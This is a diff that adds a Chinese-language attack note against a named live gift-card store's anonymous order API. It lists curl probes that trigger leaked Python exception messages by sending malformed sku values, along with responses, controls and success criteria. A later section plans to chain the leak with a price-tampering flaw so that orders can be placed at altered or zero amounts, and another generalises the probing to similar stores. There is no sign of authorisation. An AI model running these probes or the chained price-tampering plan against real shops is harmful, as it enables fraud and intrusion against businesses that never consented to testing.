@@ -1,0 +1,87 @@
+# ReloadHero POST /api/get-order-id/ — sku 类型混淆导致 Python 异常原文回显（CWE-209）
+
+目标：https://www.reloadhero.com
+鉴权：无（匿名，零 Cookie / 零 token）
+副作用：本组探针全部 simulate:true，不建单、不产生支付凭据
+
+## 0. 前置
+- 网络可达 443；若本机有系统代理且被 Cloudflare 拦，先 `--noproxy '*'` 或换出口。
+- 路由命中的确认信号：响应头 `x-matched-path: /api/get-order-id`。
+- 请求体只保留最小字段（cartItems / simulate / email），越简单越容易稳住判据。
+
+## 1. 主判据（dict 型 sku）
+
+```bash
+curl -sk -A "$ARTEX_UA" -H 'Content-Type: application/json' -X POST \
+  https://www.reloadhero.com/api/get-order-id/ \
+  --data '{"cartItems":[{"sku":{"a":1},"priceValue":1000,"quantity":1}],"simulate":true,"email":"a@b.c"}'
+```
+
+响应：
+
+```
+HTTP/2 200
+x-matched-path: /api/get-order-id
+content-type: application/json
+
+{"is_stock_available":false,"errors":["'dict' object has no attribute 'split'"]}
+```
+
+原理：业务层把 `cartItems[].sku` 直接交给 `str.split()`（推断用于按 '-' 拆出品牌/面值段），
+未做类型校验；`except Exception as e` 之后把 `str(e)` 原样拼进 `errors[]` 返回。
+
+## 2. 类型矩阵（逐个替换 sku 值，全部 200）
+
+| sku 值 | errors[0] |
+|---|---|
+| `{"a":1}` | `'dict' object has no attribute 'split'` |
+| `123` | `'int' object has no attribute 'split'` |
+| `[1]` | `'list' object has no attribute 'split'` |
+| `true` | `'bool' object has no attribute 'split'` |
+| `1.5` | `'float' object has no attribute 'split'` |
+
+五型一致复现即成立：同一代码路径、同一 AttributeError，非输入反射。
+
+## 3. 阴性 / 阳性对照（必做）
+
+```bash
+# 阴性：null 被判空拦下，说明校验只到存在性，没到类型
+--data '{"cartItems":[{"sku":null,"priceValue":1000,"quantity":1}],"simulate":true,"email":"a@b.c"}'
+# -> {"is_stock_available":false,"errors":["sku is missing"]}
+
+# 阳性：合法 sku 走正常分支
+--data '{"cartItems":[{"sku":"Razer-Gold-10-USD","priceValue":1000,"priceCurrency":"USD","nominalValue":1000,"nominalCurrency":"USD","fixedServiceFee":0,"percentageServiceFee":0,"quantity":1}],"simulate":true,"email":"a@b.c"}'
+# -> 200 {"is_stock_available":true,"sku":"Razer-Gold-10-USD","discount_currency":null,"discount_amount":0}
+```
+
+## 4. 5xx 面对照（界定泄露范围）
+
+```bash
+--data 'null'
+# -> HTTP/2 500 {"statusCode":500,"message":"An unknown error occurred.","errors":["An unknown error occurred."]}
+```
+
+Next 层默认错误处理只给通用文案，无堆栈、无 `x-vercel-error` / `x-amzn-*`。
+即泄露仅发生在业务层 catch 分支，范围有限（无绝对路径、无内部主机名、无凭据），故定级 low。
+
+## 5. 判据
+
+- 成立：HTTP 200 + body 含 `errors` 数组，且元素形如 `'<python类型名>' object has no attribute 'split'`。
+- 不成立/需换打法：
+  - 只回 `sku is missing` → 值被判空吃掉，换非空畸形值；
+  - 回 204 空体 → 走了 createOrder/建单分支或价格校验，换 simulate:true 且不带 createOrder；
+  - 回 Cloudflare 页 → 出口被拦，先确认 `x-matched-path`。
+
+## 6. 后续利用方向（本条的真正价值）
+
+1. 确认 sku 解析是 `split('-')` 后，用 `sku="a-b"` / `sku="a-b-c"` 观察 `is_stock_available` 与后续错误变化，
+   在线还原 sku 的段位含义（品牌-面值-币种），为构造合法卡对象服务。
+2. 与同端点的价格篡改条目串联：先用本条摸清 sku 结构，再拿 `createOrder:true` 打金额（见 kb code
+   `reloadhero-api-get-order-id-client-price-trust-zero-purchase`）。
+3. 若后续出现含 traceback / 路径 / 库版本的更详细回显，再升档重报。
+
+## 7. 同类目标通用打法
+
+Next.js 商店 API route + Python/Node 业务后端混搭时，对每个接收对象数组的匿名端点（cartItems、items、orderLines），
+把数组元素里的标量字段逐个换成 `{}` / `[]` / `123` / `true` / `1.5`，看 `errors` / `message` 是否回吐框架原生异常文案。
+一条命中即确认「后端语言 + 解析链路 + 无类型校验」，成本一发请求、零副作用。
